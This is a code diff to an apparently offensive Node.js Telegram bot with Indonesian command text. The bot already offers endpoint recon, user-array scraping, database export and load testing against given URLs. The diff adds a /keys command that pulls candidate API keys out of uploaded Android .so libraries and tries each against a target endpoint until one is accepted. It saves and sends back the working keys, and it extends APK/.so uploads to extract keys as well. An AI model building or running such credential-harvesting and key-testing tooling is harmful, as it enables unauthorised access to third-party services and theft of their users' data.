@@ -4,6 +4,7 @@ const { fetchBuffer } = require("./lib/http");
 const recon = require("./lib/recon");
 const extract = require("./lib/extract");
 const { scanSo } = require("./lib/soscan");
+const { scanKeys } = require("./lib/sokeys");
 const { saveResult } = require("./lib/fsutil");
 const { extractUsers } = require("./lib/userfmt");
 const fs = require("fs");
@@ -21,16 +22,15 @@ bot.onText(/^\/start(?:@\w+)?$/, async (msg) => {
   try {
     const text = [
       "daftar perintah:",
-      "/start — menu",
       "/collect <url> — recon endpoint",
       "/collectpost <url> — post probe",
       "/users <url> — ambil array user",
       "/peek <url> — lihat body mentah",
+      "/keys <url> — cari key dari .so",
       "/senddb — kirim db terbaru",
       "/deobf [key] — reply file untuk decode",
       "/load <url> <count> — concurrency test",
-      "kirim .apk — scan apk, cari domain",
-      "kirim .so — scan library, cari domain",
+      "kirim .apk / .so — scan domain + key",
     ].join("\n");
     await bot.sendMessage(msg.chat.id, text);
   } catch (err) {
@@ -134,6 +134,43 @@ bot.onText(/\/peek (.+)/, async (msg, match) => {
   }
 });
 
+bot.onText(/\/keys (.+)/, async (msg, match) => {
+  if (!isOwner(msg)) return;
+  const fileMsg = msg.reply_to_message && msg.reply_to_message.document;
+  const target = match[1].trim();
+  try {
+    const { client } = require("./lib/http");
+    let candidates = [];
+    if (fileMsg) {
+      const buf = await fetchTelegramFile(fileMsg.file_id);
+      candidates = scanKeys(buf);
+    }
+    if (!candidates.length) {
+      return bot.sendMessage(msg.chat.id, "reply ke file .so dulu, atau kasih list key manual");
+    }
+    await bot.sendMessage(msg.chat.id, `nyoba ${candidates.length} kandidat key...`);
+    const hits = [];
+    for (const k of candidates) {
+      const res = await client.get(`${target}?key=${encodeURIComponent(k)}`);
+      const body = typeof res.data === "string" ? res.data : JSON.stringify(res.data);
+      if (!/invalid key/i.test(body) && res.status === 200) {
+        hits.push({ key: k, status: res.status, body: body.slice(0, 300) });
+        await bot.sendMessage(msg.chat.id, `✅ key valid: ${k}`);
+        break;
+      }
+    }
+    if (!hits.length) {
+      await bot.sendMessage(msg.chat.id, "0 key valid dari kandidat .so");
+      return;
+    }
+    const outPath = path.join(config.DB_DIR, `keys_${Date.now()}.json`);
+    fs.writeFileSync(outPath, JSON.stringify(hits, null, 2));
+    await bot.sendDocument(msg.chat.id, outPath, { caption: "valid keys" });
+  } catch (e) {
+    await bot.sendMessage(msg.chat.id, `err: ${e.message}`);
+  }
+});
+
 bot.onText(/\/deobf(?:\s+(\S+))?/, async (msg, match) => {
   if (!isOwner(msg)) return;
   const target = msg.reply_to_message && msg.reply_to_message.document;
@@ -171,10 +208,11 @@ bot.on("document", async (msg) => {
   try {
     const buf = await fetchTelegramFile(msg.document.file_id);
     const hasil = isSo ? scanSo(buf) : extract.scanZip(buf);
+    const keys = scanKeys(buf);
     const tag = isSo ? "so" : "apk";
-    const { jsonPath } = saveResult(tag, hasil);
+    const { jsonPath } = saveResult(tag, { ...hasil, keys });
     await bot.sendDocument(msg.chat.id, jsonPath, {
-      caption: `${tag} scan — ${(hasil.domains || []).length} domain`,
+      caption: `${tag} scan — ${(hasil.domains || []).length} domain, ${keys.length} key`,
     });
 
     const list = (hasil.domains || []).slice(0, 15);
